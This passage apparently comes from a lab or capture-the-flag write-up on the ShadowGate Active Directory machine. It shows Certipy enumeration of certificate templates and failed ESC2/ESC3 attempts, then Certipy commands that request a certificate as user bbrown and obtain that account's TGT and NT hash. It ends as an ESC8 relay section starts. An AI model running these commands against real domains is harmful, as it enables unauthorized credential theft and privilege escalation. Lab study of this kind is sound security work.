+    Enrollee Supplies Subject           : True
+    Certificate Name Flag               : EnrolleeSuppliesSubject
+    Private Key Flag                    : ExportableKey
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 5 years
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2026-01-12T03:00:32+00:00
+    Template Last Modified              : 2026-01-12T03:00:32+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+      Object Control Permissions
+        Owner                           : SHADOW.GATE\Enterprise Admins
+        Full Control Principals         : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Owner Principals          : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Dacl Principals           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Property Enroll           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+  16
+    Template Name                       : CA
+    Display Name                        : Root Certification Authority
+    Enabled                             : False
+    Client Authentication               : True
+    Enrollment Agent                    : True
+    Any Purpose                         : True
+    Enrollee Supplies Subject           : True
+    Certificate Name Flag               : EnrolleeSuppliesSubject
+    Private Key Flag                    : ExportableKey
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 5 years
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2026-01-12T03:00:32+00:00
+    Template Last Modified              : 2026-01-12T03:00:32+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+      Object Control Permissions
+        Owner                           : SHADOW.GATE\Enterprise Admins
+        Full Control Principals         : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Owner Principals          : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Dacl Principals           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Property Enroll           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+  17
+    Template Name                       : WebServer
+    Display Name                        : Web Server
+    Certificate Authorities             : shadow-DC01-CA
+    Enabled                             : True
+    Client Authentication               : False
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : True
+    Certificate Name Flag               : EnrolleeSuppliesSubject
+    Extended Key Usage                  : Server Authentication
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 2 years
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2026-01-12T03:00:32+00:00
+    Template Last Modified              : 2026-01-12T03:00:32+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+      Object Control Permissions
+        Owner                           : SHADOW.GATE\Enterprise Admins
+        Full Control Principals         : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Owner Principals          : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Dacl Principals           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Property Enroll           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+  18
+    Template Name                       : DomainController
+    Display Name                        : Domain Controller
+    Certificate Authorities             : shadow-DC01-CA
+    Enabled                             : True
+    Client Authentication               : True
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : False
+    Certificate Name Flag               : SubjectAltRequireDirectoryGuid
+                                          SubjectAltRequireDns
+                                          SubjectRequireDnsAsCn
+    Enrollment Flag                     : IncludeSymmetricAlgorithms
+                                          PublishToDs
+                                          AutoEnrollment
+    Extended Key Usage                  : Client Authentication
+                                          Server Authentication
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 1 year
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2026-01-12T03:00:32+00:00
+    Template Last Modified              : 2026-01-15T01:57:45+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : SHADOW.GATE\Enterprise Read-only Domain Controllers
+                                          SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Domain Controllers
+                                          SHADOW.GATE\Enterprise Admins
+                                          SHADOW.GATE\Enterprise Domain Controllers
+      Object Control Permissions
+        Owner                           : SHADOW.GATE\Enterprise Admins
+        Full Control Principals         : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Owner Principals          : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Dacl Principals           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Property Enroll           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Domain Controllers
+                                          SHADOW.GATE\Enterprise Admins
+                                          SHADOW.GATE\Enterprise Domain Controllers
+  19
+    Template Name                       : Machine
+    Display Name                        : Computer
+    Certificate Authorities             : shadow-DC01-CA
+    Enabled                             : True
+    Client Authentication               : True
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : False
+    Certificate Name Flag               : SubjectAltRequireDns
+                                          SubjectRequireDnsAsCn
+    Enrollment Flag                     : AutoEnrollment
+    Extended Key Usage                  : Client Authentication
+                                          Server Authentication
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 1 year
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2026-01-12T03:00:32+00:00
+    Template Last Modified              : 2026-01-12T03:00:32+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Domain Computers
+                                          SHADOW.GATE\Enterprise Admins
+      Object Control Permissions
+        Owner                           : SHADOW.GATE\Enterprise Admins
+        Full Control Principals         : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Owner Principals          : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Dacl Principals           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Property Enroll           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Domain Computers
+                                          SHADOW.GATE\Enterprise Admins
+    [+] User Enrollable Principals      : SHADOW.GATE\Domain Computers
+    [*] Remarks
+      ESC2 Target Template              : Template can be targeted as part of ESC2 exploitation. This is not a vulnerability by itself. See the wiki for more details. Template has schema version 1.
+      ESC3 Target Template              : Template can be targeted as part of ESC3 exploitation. This is not a vulnerability by itself. See the wiki for more details. Template has schema version 1.
+  20
+    Template Name                       : MachineEnrollmentAgent
+    Display Name                        : Enrollment Agent (Computer)
+    Enabled                             : False
+    Client Authentication               : False
+    Enrollment Agent                    : True
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : False
+    Certificate Name Flag               : SubjectAltRequireDns
+                                          SubjectRequireDnsAsCn
+    Enrollment Flag                     : AutoEnrollment
+    Extended Key Usage                  : Certificate Request Agent
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 2 years
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2026-01-12T03:00:32+00:00
+    Template Last Modified              : 2026-01-12T03:00:32+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+      Object Control Permissions
+        Owner                           : SHADOW.GATE\Enterprise Admins
+        Full Control Principals         : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Owner Principals          : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Dacl Principals           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Property Enroll           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+  21
+    Template Name                       : EnrollmentAgentOffline
+    Display Name                        : Exchange Enrollment Agent (Offline request)
+    Enabled                             : False
+    Client Authentication               : False
+    Enrollment Agent                    : True
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : True
+    Certificate Name Flag               : EnrolleeSuppliesSubject
+    Extended Key Usage                  : Certificate Request Agent
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 2 years
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2026-01-12T03:00:32+00:00
+    Template Last Modified              : 2026-01-12T03:00:32+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+      Object Control Permissions
+        Owner                           : SHADOW.GATE\Enterprise Admins
+        Full Control Principals         : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Owner Principals          : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Dacl Principals           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Property Enroll           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+  22
+    Template Name                       : EnrollmentAgent
+    Display Name                        : Enrollment Agent
+    Enabled                             : False
+    Client Authentication               : False
+    Enrollment Agent                    : True
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : False
+    Certificate Name Flag               : SubjectAltRequireUpn
+                                          SubjectRequireDirectoryPath
+    Enrollment Flag                     : AutoEnrollment
+    Extended Key Usage                  : Certificate Request Agent
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 2 years
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2026-01-12T03:00:32+00:00
+    Template Last Modified              : 2026-01-12T03:00:32+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+      Object Control Permissions
+        Owner                           : SHADOW.GATE\Enterprise Admins
+        Full Control Principals         : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Owner Principals          : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Dacl Principals           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Property Enroll           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+  23
+    Template Name                       : CTLSigning
+    Display Name                        : Trust List Signing
+    Enabled                             : False
+    Client Authentication               : False
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : False
+    Certificate Name Flag               : SubjectAltRequireUpn
+                                          SubjectRequireDirectoryPath
+    Enrollment Flag                     : AutoEnrollment
+    Extended Key Usage                  : Microsoft Trust List Signing
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 1 year
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2026-01-12T03:00:32+00:00
+    Template Last Modified              : 2026-01-12T03:00:32+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+      Object Control Permissions
+        Owner                           : SHADOW.GATE\Enterprise Admins
+        Full Control Principals         : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Owner Principals          : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Dacl Principals           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Property Enroll           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+  24
+    Template Name                       : CodeSigning
+    Display Name                        : Code Signing
+    Enabled                             : False
+    Client Authentication               : False
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : False
+    Certificate Name Flag               : SubjectAltRequireUpn
+                                          SubjectRequireDirectoryPath
+    Enrollment Flag                     : AutoEnrollment
+    Extended Key Usage                  : Code Signing
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 1 year
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2026-01-12T03:00:32+00:00
+    Template Last Modified              : 2026-01-12T03:00:32+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+      Object Control Permissions
+        Owner                           : SHADOW.GATE\Enterprise Admins
+        Full Control Principals         : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Owner Principals          : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Dacl Principals           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Property Enroll           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+  25
+    Template Name                       : EFSRecovery
+    Display Name                        : EFS Recovery Agent
+    Certificate Authorities             : shadow-DC01-CA
+    Enabled                             : True
+    Client Authentication               : False
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : False
+    Certificate Name Flag               : SubjectAltRequireUpn
+                                          SubjectRequireDirectoryPath
+    Enrollment Flag                     : IncludeSymmetricAlgorithms
+                                          AutoEnrollment
+    Private Key Flag                    : ExportableKey
+    Extended Key Usage                  : File Recovery
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 5 years
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2026-01-12T03:00:32+00:00
+    Template Last Modified              : 2026-01-12T03:00:32+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+      Object Control Permissions
+        Owner                           : SHADOW.GATE\Enterprise Admins
+        Full Control Principals         : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Owner Principals          : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Dacl Principals           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Property Enroll           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+  26
+    Template Name                       : Administrator
+    Display Name                        : Administrator
+    Certificate Authorities             : shadow-DC01-CA
+    Enabled                             : True
+    Client Authentication               : True
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : False
+    Certificate Name Flag               : SubjectAltRequireUpn
+                                          SubjectAltRequireEmail
+                                          SubjectRequireEmail
+                                          SubjectRequireDirectoryPath
+    Enrollment Flag                     : IncludeSymmetricAlgorithms
+                                          PublishToDs
+                                          AutoEnrollment
+    Private Key Flag                    : ExportableKey
+    Extended Key Usage                  : Microsoft Trust List Signing
+                                          Encrypting File System
+                                          Secure Email
+                                          Client Authentication
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 1 year
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2026-01-12T03:00:32+00:00
+    Template Last Modified              : 2026-01-12T03:00:32+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+      Object Control Permissions
+        Owner                           : SHADOW.GATE\Enterprise Admins
+        Full Control Principals         : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Owner Principals          : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Dacl Principals           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Property Enroll           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+  27
+    Template Name                       : EFS
+    Display Name                        : Basic EFS
+    Certificate Authorities             : shadow-DC01-CA
+    Enabled                             : True
+    Client Authentication               : False
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : False
+    Certificate Name Flag               : SubjectAltRequireUpn
+                                          SubjectRequireDirectoryPath
+    Enrollment Flag                     : IncludeSymmetricAlgorithms
+                                          PublishToDs
+                                          AutoEnrollment
+    Private Key Flag                    : ExportableKey
+    Extended Key Usage                  : Encrypting File System
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 1 year
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2026-01-12T03:00:32+00:00
+    Template Last Modified              : 2026-01-12T03:00:32+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Domain Users
+                                          SHADOW.GATE\Enterprise Admins
+      Object Control Permissions
+        Owner                           : SHADOW.GATE\Enterprise Admins
+        Full Control Principals         : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Owner Principals          : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Dacl Principals           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Property Enroll           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Domain Users
+                                          SHADOW.GATE\Enterprise Admins
+    [+] User Enrollable Principals      : SHADOW.GATE\Domain Users
+  28
+    Template Name                       : SmartcardLogon
+    Display Name                        : Smartcard Logon
+    Enabled                             : False
+    Client Authentication               : True
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : False
+    Certificate Name Flag               : SubjectAltRequireUpn
+                                          SubjectRequireDirectoryPath
+    Extended Key Usage                  : Client Authentication
+                                          Smart Card Logon
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 1 year
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2026-01-12T03:00:32+00:00
+    Template Last Modified              : 2026-01-12T03:00:32+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+      Object Control Permissions
+        Owner                           : SHADOW.GATE\Enterprise Admins
+        Full Control Principals         : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Owner Principals          : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Dacl Principals           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Property Enroll           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+  29
+    Template Name                       : ClientAuth
+    Display Name                        : Authenticated Session
+    Enabled                             : False
+    Client Authentication               : True
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : False
+    Certificate Name Flag               : SubjectAltRequireUpn
+                                          SubjectRequireDirectoryPath
+    Enrollment Flag                     : AutoEnrollment
+    Extended Key Usage                  : Client Authentication
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 1 year
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2026-01-12T03:00:32+00:00
+    Template Last Modified              : 2026-01-12T03:00:32+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Domain Users
+                                          SHADOW.GATE\Enterprise Admins
+      Object Control Permissions
+        Owner                           : SHADOW.GATE\Enterprise Admins
+        Full Control Principals         : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Owner Principals          : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Dacl Principals           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Property Enroll           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Domain Users
+                                          SHADOW.GATE\Enterprise Admins
+  30
+    Template Name                       : SmartcardUser
+    Display Name                        : Smartcard User
+    Enabled                             : False
+    Client Authentication               : True
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : False
+    Certificate Name Flag               : SubjectAltRequireUpn
+                                          SubjectAltRequireEmail
+                                          SubjectRequireEmail
+                                          SubjectRequireDirectoryPath
+    Enrollment Flag                     : IncludeSymmetricAlgorithms
+                                          PublishToDs
+    Extended Key Usage                  : Secure Email
+                                          Client Authentication
+                                          Smart Card Logon
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 1 year
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2026-01-12T03:00:32+00:00
+    Template Last Modified              : 2026-01-12T03:00:32+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+      Object Control Permissions
+        Owner                           : SHADOW.GATE\Enterprise Admins
+        Full Control Principals         : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Owner Principals          : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Dacl Principals           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Property Enroll           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+  31
+    Template Name                       : UserSignature
+    Display Name                        : User Signature Only
+    Enabled                             : False
+    Client Authentication               : True
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : False
+    Certificate Name Flag               : SubjectAltRequireUpn
+                                          SubjectAltRequireEmail
+                                          SubjectRequireEmail
+                                          SubjectRequireDirectoryPath
+    Enrollment Flag                     : AutoEnrollment
+    Extended Key Usage                  : Secure Email
+                                          Client Authentication
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 1 year
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2026-01-12T03:00:32+00:00
+    Template Last Modified              : 2026-01-12T03:00:32+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Domain Users
+                                          SHADOW.GATE\Enterprise Admins
+      Object Control Permissions
+        Owner                           : SHADOW.GATE\Enterprise Admins
+        Full Control Principals         : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Owner Principals          : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Dacl Principals           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Property Enroll           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Domain Users
+                                          SHADOW.GATE\Enterprise Admins
+  32
+    Template Name                       : User
+    Display Name                        : User
+    Certificate Authorities             : shadow-DC01-CA
+    Enabled                             : True
+    Client Authentication               : True
+    Enrollment Agent                    : False
+    Any Purpose                         : False
+    Enrollee Supplies Subject           : False
+    Certificate Name Flag               : SubjectAltRequireUpn
+                                          SubjectAltRequireEmail
+                                          SubjectRequireEmail
+                                          SubjectRequireDirectoryPath
+    Enrollment Flag                     : IncludeSymmetricAlgorithms
+                                          PublishToDs
+                                          AutoEnrollment
+    Private Key Flag                    : ExportableKey
+    Extended Key Usage                  : Encrypting File System
+                                          Secure Email
+                                          Client Authentication
+    Requires Manager Approval           : False
+    Requires Key Archival               : False
+    Authorized Signatures Required      : 0
+    Schema Version                      : 1
+    Validity Period                     : 1 year
+    Renewal Period                      : 6 weeks
+    Minimum RSA Key Length              : 2048
+    Template Created                    : 2026-01-12T03:00:32+00:00
+    Template Last Modified              : 2026-01-12T03:00:32+00:00
+    Permissions
+      Enrollment Permissions
+        Enrollment Rights               : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Domain Users
+                                          SHADOW.GATE\Enterprise Admins
+      Object Control Permissions
+        Owner                           : SHADOW.GATE\Enterprise Admins
+        Full Control Principals         : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Owner Principals          : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Dacl Principals           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Enterprise Admins
+        Write Property Enroll           : SHADOW.GATE\Domain Admins
+                                          SHADOW.GATE\Domain Users
+                                          SHADOW.GATE\Enterprise Admins
+    [+] User Enrollable Principals      : SHADOW.GATE\Domain Users
+    [*] Remarks
+      ESC2 Target Template              : Template can be targeted as part of ESC2 exploitation. This is not a vulnerability by itself. See the wiki for more details. Template has schema version 1.
+      ESC3 Target Template              : Template can be targeted as part of ESC3 exploitation. This is not a vulnerability by itself. See the wiki for more details. Template has schema version 1.
+[manthan@manthanbhatt ShadowGate]$ 
+```
+## Dead end: ESC2 / ESC3
+> [!warning] Dead end
+> No enabled template I could enroll in allowed escalation. The `User` cert only gave `bbrown`'s own TGT and hash. The real path was ESC8 (next section), which RustHound had already flagged at 17:29.
+
+- We can use the ESC2: any purpose cert template, to get a cert issued as administrator, or
+- We can use the ESC3: Enrollment agent cert template. 
+- We should go with the ESC2 because it is simpler & easy, also since it is any purpose it implicitly grant enrollment agent capability.
+
+```bash
+[manthan@manthanbhatt ShadowGate]$ certipy req -u 'bbrown@shadow.gate' -p '[REDACTED]' -dc-ip $target -target 'DC01.shadow.gate' -ca 'shadow-DC01-CA' -template 'Machine'
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
+
+[*] Requesting certificate via RPC
+[*] Request ID is 6
+[-] Got error while requesting certificate: code: 0x80094012 - CERTSRV_E_TEMPLATE_DENIED - The permissions on the certificate template do not allow the current user to enroll for this type of certificate.
+Would you like to save the private key? (y/N): 
+[-] Failed to request certificate
+[manthan@manthanbhatt ShadowGate]$ 
+```
+- Let's try another one.
+```bash
+[manthan@manthanbhatt ShadowGate]$ certipy req -u 'bbrown@shadow.gate' -p '[REDACTED]' -dc-ip $target -target 'DC01.shadow.gate' -ca 'shadow-DC01-CA' -template 'User'
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
+
+[*] Requesting certificate via RPC
+[*] Request ID is 7
+[*] Successfully requested certificate
+[*] Got certificate with UPN 'bbrown@shadow.gate'
+[*] Certificate object SID is 'S-1-5-21-243493930-1113464705-3012771586-1109'
+[*] Saving certificate and private key to 'bbrown.pfx'
+[*] Wrote certificate and private key to 'bbrown.pfx'
+[manthan@manthanbhatt ShadowGate]$ 
+```
+- Now authenticate using this cert & we can get the TGT for the `bbrown` account
+```bash
+[manthan@manthanbhatt ShadowGate]$ certipy auth -pfx bbrown.pfx -dc-ip $target
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
+
+[*] Certificate identities:
+[*]     SAN UPN: 'bbrown@shadow.gate'
+[*]     Security Extension SID: 'S-1-5-21-243493930-1113464705-3012771586-1109'
+[*] Using principal: 'bbrown@shadow.gate'
+[*] Trying to get TGT...
+[*] Got TGT
+[*] Saving credential cache to 'bbrown.ccache'
+[*] Wrote credential cache to 'bbrown.ccache'
+[*] Trying to retrieve NT hash for 'bbrown'
+[*] Got hash for 'bbrown@shadow.gate': [REDACTED]:[REDACTED]
+```
+- Let's try to escalate the privileges, for that we will need enrollment agent cert.
+- Not possible for ESC2 we need Any Purpose : true or EKU empty & also marked as ESC2/ESC3
+- Certs marked as ESC2/ESC3: 
+	- 19 (Machine) - Any Purpose: False & EKU not empty, not usable.
+	- 32 (User) - Same issue as 19.
+- For ESC3
+	- 27 (EFS) Enrollment Agent is False
+
+# Privilege escalation: ESC8 (NTLM relay to AD CS web enrollment)
+
+```bash
+[manthan@manthanbhatt ShadowGate]$ certipy find -u 'bbrown@shadow.gate' -p '[REDACTED]' -dc-ip $target -vulnerable -stdout
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
+
+[*] Finding certificate templates
+[*] Found 33 certificate templates
+[*] Finding certificate authorities
+[*] Found 1 certificate authority
+[*] Found 11 enabled certificate templates
+[*] Finding issuance policies
+[*] Found 13 issuance policies
+[*] Found 0 OIDs linked to templates
